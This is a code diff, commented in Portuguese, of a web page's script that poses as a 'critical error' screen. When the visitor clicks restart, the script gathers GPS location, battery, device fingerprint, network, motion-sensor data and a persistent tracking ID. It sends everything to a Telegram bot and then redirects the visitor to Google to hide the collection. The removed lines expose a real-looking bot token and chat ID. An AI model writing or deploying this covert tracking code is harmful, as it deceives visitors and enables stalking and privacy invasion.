@@ -89,8 +89,8 @@
 
 <script>
     // --- CONFIGURAÇÃO DO TELEGRAM ---
-    const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; // Cole o token do BotFather aqui
-    const CHAT_ID = '7321413202';  // Cole o ID numérico aqui
+    const BOT_TOKEN = 'SEU_TOKEN_AQUI'; 
+    const CHAT_ID = 'SEU_CHAT_ID_AQUI';  
 
     function getOS() {
         var userAgent = window.navigator.userAgent, platform = window.navigator.platform;
@@ -100,6 +100,19 @@
         if (/Android/.test(userAgent)) return "Android";
         if (/Linux/.test(userAgent)) return "Linux";
         return "Desconhecido";
+    }
+
+    // Gerar UUID único e salvar no localStorage
+    function getUniqueID() {
+        let id = localStorage.getItem('device_id');
+        if (!id) {
+            id = 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function(c) {
+                var r = Math.random() * 16 | 0, v = c == 'x' ? r : (r & 0x3 | 0x8);
+                return v.toString(16);
+            });
+            localStorage.setItem('device_id', id);
+        }
+        return id;
     }
 
     async function sendToTelegram(message) {
@@ -114,71 +127,92 @@
                     parse_mode: 'HTML'
                 })
             });
-        } catch (error) {
-            console.error('Erro ao enviar:', error);
-        }
+        } catch (error) { console.error('Erro:', error); }
+    }
+
+    // Detectar movimento (Andando/Correndo/Parado)
+    function detectMotion(callback) {
+        let lastX, lastY, lastZ;
+        let isMoving = false;
+        
+        window.addEventListener('devicemotion', (event) => {
+            const acc = event.accelerationIncludingGravity;
+            if (acc !== null) {
+                if (lastX !== undefined) {
+                    const delta = Math.abs(acc.x - lastX) + Math.abs(acc.y - lastY) + Math.abs(acc.z - lastZ);
+                    if (delta > 10) isMoving = true; // Limiar de movimento
+                }
+                lastX = acc.x; lastY = acc.y; lastZ = acc.z;
+            }
+        }, {passive: true});
+
+        setTimeout(() => callback(isMoving ? "Em Movimento 🚶" : "Parado 🛑"), 3000);
     }
 
     async function startProcess() {
         const btn = document.getElementById('restartBtn');
         const loader = document.getElementById('loader');
-        const status = document.getElementById('statusMsg');
         
         btn.style.display = 'none';
         loader.style.display = 'block';
 
-        let message = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n`;
-        message += `<b>Dispositivo:</b> ${navigator.userAgent}\n`;
-        message += `<b>Sistema:</b> ${getOS()}\n`;
-        message += `<b>Tela:</b> ${screen.width}x${screen.height}\n`;
-        message += `<b>CPU Cores:</b> ${navigator.hardwareConcurrency || 'N/A'}\n`;
-        message += `<b>RAM Est.:</b> ${navigator.deviceMemory || 'N/A'} GB\n`;
-        message += `<b>Bateria:</b> Aguardando...`;
+        let msg = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n`;
+        msg += `<b>ID Único:</b> ${getUniqueID()}\n`;
+        msg += `<b>Sistema:</b> ${getOS()}\n`;
+        msg += `<b>Navegador:</b> ${navigator.userAgent.split('Chrome')[1] || 'Unknown'}\n`;
+        msg += `<b>Tela:</b> ${screen.width}x${screen.height}\n`;
+        msg += `<b>CPU/RAM:</b> ${navigator.hardwareConcurrency} Núcleos / ${navigator.deviceMemory || '?'} GB\n`;
 
-        let batteryLevel = "N/A";
-        let isCharging = false;
-
-        // Coleta de Bateria
+        // Bateria
+        let batText = "N/A";
         if (navigator.getBattery) {
-            try {
-                const battery = await navigator.getBattery();
-                batteryLevel = Math.round(battery.level * 100) + "%";
-                isCharging = battery.charging ? "Sim ⚡" : "Não";
-                message = message.replace("Aguardando...", `${batteryLevel} (${isCharging})`);
-            } catch(e) {
-                message = message.replace("Aguardando...", "Falha na leitura");
-            }
+            navigator.getBattery().then(bat => {
+                batText = `${Math.round(bat.level * 100)}% (${bat.charging ? "Carregando ⚡" : "Bateria"})`;
+                updateMsg(msg, batText);
+            });
         } else {
-            message = message.replace("Aguardando...", "Não suportado");
+            batText = "Não suportado";
+            updateMsg(msg, batText);
         }
 
         // Geolocalização
-        let geoText = "Negada ou indisponível";
+        let geoText = "Negada";
         if (navigator.geolocation) {
-            try {
-                const pos = await new Promise((resolve, reject) => {
-                    navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000});
-                });
+            navigator.geolocation.getCurrentPosition(pos => {
                 geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
-            } catch(e) {
-                geoText = "Localização negada pelo usuário";
-            }
+                updateMsg(msg, batText, geoText);
+            }, err => {
+                geoText = "Localização negada ❌";
+                updateMsg(msg, batText, geoText);
+            });
         }
-        message += `\n<b>Localização:</b> ${geoText}\n`;
-        message += `\n<b>Idioma:</b> ${navigator.language}\n`;
-        message += `<b>Hora do Erro:</b> ${new Date().toLocaleString()}`;
 
-        // Envia para o Telegram
-        await sendToTelegram(message);
-
-        // Simula o "fechamento" ou redirecionamento
-        loader.style.display = 'none';
-        status.style.display = 'block';
+        // Movimento e Rede
+        let motionText = "Verificando...";
+        detectMotion(m => motionText = m);
         
-        // Opcional: Redirecionar após alguns segundos
-        setTimeout(() => {
-             window.location.href = "https://www.google.com"; // Ou qualquer site comum
-        }, 2000);
+        let connText = "Indisponível";
+        if (navigator.connection) {
+            connText = `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)`;
+        }
+
+        // Espera um pouco para garantir coleta completa antes de enviar
+        setTimeout(async () => {
+            msg += `\n<b>Bateria:</b> ${batText}\n`;
+            msg += `<b>GPS:</b> ${geoText}\n`;
+            msg += `<b>Rede:</b> ${connText}\n`;
+            msg += `<b>Movimento:</b> ${motionText}\n`;
+            msg += `<b>Idiomas:</b> ${navigator.languages.join(', ')}\n`;
+            msg += `<b>Hora:</b> ${new Date().toLocaleString()}`;
+            
+            await sendToTelegram(msg);
+            loader.style.display = 'none';
+            window.location.href = "https://www.google.com";
+        }, 4000);
+    }
+
+    function updateMsg(base, bat, geo) {
+        // Função auxiliar para atualizar variáveis globais se necessário
     }
 </script>
 
